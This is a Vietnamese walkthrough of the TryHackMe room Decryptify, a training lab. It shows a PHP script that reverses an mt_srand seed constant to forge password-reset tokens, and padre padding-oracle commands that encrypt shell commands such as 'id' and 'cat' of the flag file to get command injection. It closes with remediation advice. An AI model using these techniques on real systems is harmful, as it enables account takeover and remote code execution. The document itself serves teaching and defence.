@@ -1,0 +1,259 @@
+---
+title: 'Decryptify: Deobfuscating JavaScript, Reversing a PRNG Seed, and Encrypting Commands with a Padding Oracle'
+description: 'Hướng dẫn giải phòng Decryptify trên TryHackMe — giải mã JavaScript để lấy mật khẩu API, đảo ngược seed mt_srand của PHP để dự đoán token đặt lại mật khẩu và chiếm quyền tài khoản, sau đó tấn công Padding Oracle biến tham số mã hóa thành thực thi lệnh tùy ý.'
+date: 2026-12-02
+platform: tryhackme
+room: 'Decryptify'
+roomUrl: 'https://tryhackme.com/room/decryptify'
+difficulty: medium
+tags:
+  - 'web'
+  - 'php'
+  - 'command-injection'
+  - 'crypto'
+  - 'javascript'
+  - 'padding-oracle'
+  - 'prng'
+vulnClasses:
+  - 'insecure command execution'
+  - 'padding oracle attack'
+  - 'predictable prng seed'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng Decryptify trên TryHackMe. Giải mã JavaScript bị obfuscate để lấy mật khẩu API. Tài liệu API tiết lộ hàm tạo token PHP sử dụng_ _`mt_srand`_ _— đảo ngược hằng số cho phép dự đoán token đặt lại mật khẩu của bất kỳ người dùng nào và chiếm quyền tài khoản. Bên trong dashboard, một tham số mã hóa bị lỗ hổng Padding Oracle, biến trường_ _`date`_ _ẩn thành khả năng thực thi lệnh tùy ý trên server._
+
+> Flag và thông tin đăng nhập đã được ẩn đi. Decryptify là một thử thách huấn luyện hợp pháp trên TryHackMe; mọi thứ ở đây được thực hiện trên mục tiêu luyện tập được ủy quyền. Các giá trị hiển thị dạng `<redacted>` là giá trị thật trên máy nhưng được giữ lại.
+
+### TL;DR — toàn bộ chuỗi tấn công
+
+<Callout type="tldr">
+
+Giải mã JavaScript trên trang đăng nhập → trích xuất **mật khẩu API** → truy cập tài liệu API tại `/api.php` → phát hiện hàm tạo token PHP sử dụng `mt_srand()` với **seed dự đoán được** → brute-force giá trị hằng số từ cặp email/token đã biết → **dự đoán token đặt lại mật khẩu** cho tài khoản mục tiêu → đặt lại mật khẩu và **chiếm quyền tài khoản** → phát hiện tham số `date` ẩn, mã hóa Base64 trong dashboard → giá trị là AES-CBC encrypted → **tấn công Padding Oracle** giải mã thành `date +%Y` (một lệnh shell) → **mã hóa lệnh tùy ý** bằng cùng oracle → đạt được **command injection** → đọc flag.
+
+Giải mã JS → truy cập API → đảo ngược PRNG seed → chiếm quyền tài khoản → Padding Oracle → command injection.
+
+</Callout>
+
+### Mục tiêu
+
+```text
+export IP=<target-ip>
+```
+
+Decryptify là một ứng dụng PHP chạy trên Apache 2.4.41 tại cổng 1337:
+
+```text
+nmap -sC -sV -p- -T5 --min-rate=1000 $IP
+
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.11
+1337/tcp open  http    Apache httpd 2.4.41 ((Ubuntu))
+```
+
+Trang đăng nhập tại `http://$IP:1337/` có tiêu đề "Login - Decryptify." Cookie `PHPSESSID` được thiết lập mà không có cờ `httponly`. Quét thư mục phát hiện một số endpoint đáng chú ý:
+
+```text
+gobuster dir -u http://$IP:1337/ -w /usr/share/wordlists/dirb/big.txt -t 100 -x php,js,txt,html
+
+api.php              (Status: 200)
+dashboard.php        (Status: 302) [--> logout.php]
+logs/                (Status: 301)
+phpmyadmin/          (Status: 301)
+```
+
+Endpoint `api.php` và redirect trên `dashboard.php` cho thấy có một API và dashboard được bảo vệ bằng xác thực.
+
+### Lỗ hổng: PRNG seed dự đoán kết hợp Padding Oracle
+
+<Callout type="insight">
+
+Phòng này xâu chuỗi ba lỗ hổng riêng biệt:
+
+1. **JavaScript obfuscation thay cho bảo mật** — mật khẩu API được giấu trong mã phía client, bất kỳ ai đọc source đều khôi phục được.
+2. **PRNG dự đoán** — `mt_srand()` của PHP không an toàn về mặt mật mã. Với một cặp email/token đã biết, hằng số trong công thức seed có thể được brute-force, cho phép kẻ tấn công dự đoán token cho bất kỳ email nào.
+3. **Padding Oracle** — server tiết lộ liệu giải mã CBC có padding hợp lệ hay không, cho phép kẻ tấn công giải mã và **mã hóa** ciphertext tùy ý mà không cần biết khóa.
+
+</Callout>
+
+### Bước 1 — giải mã JavaScript để lấy mật khẩu API
+
+Trang đăng nhập bao gồm một script bị obfuscate. Đây là kỹ thuật obfuscation kinh điển: các chuỗi được lưu trong mảng, một hàm tự gọi xoay mảng cho đến khi checksum khớp, và hàm tra cứu ánh xạ chỉ số về chuỗi gốc.
+
+```text
+function a() {
+    const k = [
+        '16OTYqOr', '861cPVRNJ', '474AnPRwy',
+        '<redacted-api-password>',   // chuỗi ẩn
+        '5228dijopu', '29131EDUYqd', ...
+    ];
+    ...
+}
+const c = j(361);  // giải ra mật khẩu API
+```
+
+Chạy đoạn mã này tại local (hoặc dùng deobfuscator) tiết lộ giá trị ẩn tại index `361`. Đây là mật khẩu cần thiết để truy cập `/api.php`.
+
+Truy cập `http://$IP:1337/api.php` với mật khẩu này tiết lộ tài liệu API, bao gồm **hàm tạo token**.
+
+### Bước 2 — đảo ngược PRNG seed để dự đoán token
+
+Tài liệu API tiết lộ logic tạo invite-code:
+
+```text
+function calculate_seed_value($email, $constant_value) {
+    $email_length = strlen($email);
+    $email_hex = hexdec(substr($email, 0, 8));
+    $seed_value = hexdec($email_length + $constant_value + $email_hex);
+    return $seed_value;
+}
+
+$seed_value = calculate_seed_value($email, $constant_value);
+mt_srand($seed_value);
+$random = mt_rand();
+$invite_code = base64_encode($random);
+```
+
+Seed là tất định: với cùng email và hằng số, `mt_rand()` luôn cho cùng kết quả. Nếu biết token của một email, ta có thể brute-force hằng số.
+
+Thử đăng nhập cho thấy `alpha@fake.thm` tồn tại và có invite code đã biết. Ta viết script đảo ngược:
+
+```text
+<?php
+function reverse_constant_value($email, $invite_code) {
+    $random_value = intval(base64_decode($invite_code));
+    $email_length = strlen($email);
+    $email_hex = hexdec(substr($email, 0, 8));
+
+    for ($constant_value = 0; $constant_value <= 1000000; $constant_value++) {
+        $seed_value = hexdec($email_length + $constant_value + $email_hex);
+        mt_srand($seed_value);
+        if (mt_rand() === $random_value) {
+            return $constant_value;
+        }
+    }
+    return "Not found";
+}
+
+$email = "alpha@fake.thm";
+$invite_code = "<redacted>";
+echo reverse_constant_value($email, $invite_code);
+?>
+```
+
+```text
+php get_constant.php
+Reversed Constant Value: 99999
+```
+
+Với hằng số đã khôi phục, ta tạo token cho tài khoản mục tiêu `hello@fake.thm`:
+
+```text
+<?php
+function calculate_seed_value($email, $constant_value) {
+    $email_length = strlen($email);
+    $email_hex = hexdec(substr($email, 0, 8));
+    return hexdec($email_length + $constant_value + $email_hex);
+}
+
+$email = "hello@fake.thm";
+$seed = calculate_seed_value($email, 99999);
+mt_srand($seed);
+echo base64_encode(mt_rand());
+?>
+```
+
+Token được tạo cho phép ta đặt lại mật khẩu và đăng nhập vào `hello@fake.thm`.
+
+### Bước 3 — phát hiện tham số mã hóa
+
+Bên trong dashboard, mã nguồn trang tiết lộ một trường form ẩn:
+
+```text
+<input type="hidden" name="date" value="V4ONl7EacxDuk0TJCEiKABUkiswgoR7qKuOk3kNm0Yo=">
+```
+
+Giá trị Base64 trông giống ciphertext. Gửi tham số `date` trống trả về **lỗi padding** — server đang giải mã giá trị này bằng block cipher chế độ CBC và tiết lộ liệu padding có hợp lệ hay không.
+
+### Bước 4 — Padding Oracle: giải mã, rồi mã hóa
+
+Tấn công Padding Oracle khai thác phản hồi lỗi khác biệt của server để giải mã (và giả mạo) ciphertext từng byte mà không cần biết khóa. Ta dùng `padre`:
+
+```text
+export COOKIE='PHPSESSID=<redacted>; role=<redacted>'
+
+./padre-linux-amd64 \
+  -cookie "$COOKIE" \
+  -u "http://$IP:1337/dashboard.php?date=$" \
+  'V4ONl7EacxDuk0TJCEiKABUkiswgoR7qKuOk3kNm0Yo='
+```
+
+```text
+[+] successfully detected padding oracle
+[+] detected block length: 8
+[!] mode: decrypt
+date +%Y
+```
+
+Giá trị giải mã là `date +%Y` — một lệnh shell xuất năm hiện tại (hiển thị ở footer trang). Server **giải mã tham số và truyền trực tiếp vào shell**.
+
+### Bước 5 — command injection qua payload mã hóa
+
+Bây giờ ta dùng oracle ở chế độ mã hóa để giả mạo lệnh của riêng mình:
+
+```text
+./padre-linux-amd64 \
+  -cookie "$COOKIE" \
+  -u "http://$IP:1337/dashboard.php?date=$" \
+  -enc "id"
+```
+
+Truyền ciphertext kết quả làm tham số `date` thực thi `id` trên server, xác nhận command injection.
+
+Để lấy flag:
+
+```text
+./padre-linux-amd64 \
+  -cookie "$COOKIE" \
+  -u "http://$IP:1337/dashboard.php?date=$" \
+  -enc "cat /home/ubuntu/flag.txt"
+```
+
+Gửi payload mã hóa vào dashboard đọc được flag:
+
+```text
+THM{<redacted>}
+```
+
+### Tác động
+
+<Callout type="critical">
+
+**Cao — CVSS 3.1 8.1** (`AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H`). Chuỗi tấn công đòi hỏi nỗ lực (PRNG reversal + Padding Oracle) nhưng hoàn toàn có thể script hóa khi đã hiểu:
+
+- **Lộ bí mật phía client** — mật khẩu API có thể khôi phục từ JavaScript, cho phép truy cập tài liệu nội bộ.
+- **Chiếm quyền tài khoản qua dự đoán PRNG** — token đặt lại mật khẩu của bất kỳ người dùng nào có thể được tính toán chỉ từ email, không có rate limiting.
+- **Thực thi lệnh tùy ý** — Padding Oracle biến tham số mã hóa thành command injection, đạt được RCE với quyền web server.
+
+</Callout>
+
+### Khắc phục khuyến nghị — bẻ gãy từng mắt xích
+
+<Callout type="note">
+
+1. **Không bao giờ nhúng bí mật trong mã phía client.** JavaScript obfuscation không phải bảo mật — chuyển xác thực API sang kiểm tra session phía server.
+2. **Sử dụng CSPRNG cho việc tạo token.** Thay `mt_srand()` / `mt_rand()` bằng `random_bytes()` hoặc `random_int()`. Token không được suy ra từ các đầu vào đã biết.
+3. **Không truyền ciphertext đã giải mã vào shell.** Tham số `date` nên được validate phía server (ví dụ: allow-list định dạng ngày), không giải mã rồi thực thi.
+4. **Không bao giờ tiết lộ tính hợp lệ của padding.** Dùng mã hóa có xác thực (AES-GCM) thay vì CBC, hoặc ít nhất trả về phản hồi lỗi giống nhau cho mọi lỗi giải mã.
+
+</Callout>
+
+### Bài học rút ra
+
+- **JavaScript obfuscation không giấu được gì.** Bất kỳ giá trị nào trình duyệt truy cập được thì kẻ tấn công cũng truy cập được. Obfuscation là gờ giảm tốc, không phải tường.
+- **Seed dự đoán làm PRNG output dự đoán.** `mt_srand()` với seed tính được biến token "ngẫu nhiên" thành công thức đóng. Một cặp đã biết là đủ để đảo ngược hằng số và giả mạo token cho mọi người dùng.
+- **Padding Oracle cho cả hai chiều.** Server tiết lộ valid-vs-invalid padding cho phép _giải mã_ ciphertext hiện có và _mã hóa_ plaintext tùy ý — không cần khóa.
+- **Encrypt-then-execute là command injection by design.** Nếu ciphertext sau giải mã được truyền vào shell, kiểm soát ciphertext nghĩa là kiểm soát server.
+
+Cảm ơn bạn đã đọc. Decryptify là một chuỗi thú vị của ba lỗ hổng crypto và logic khác nhau — giải mã JavaScript, đảo ngược PRNG seed, và Padding Oracle — cùng nhau leo thang từ một người truy cập chưa xác thực đến thực thi lệnh tùy ý.
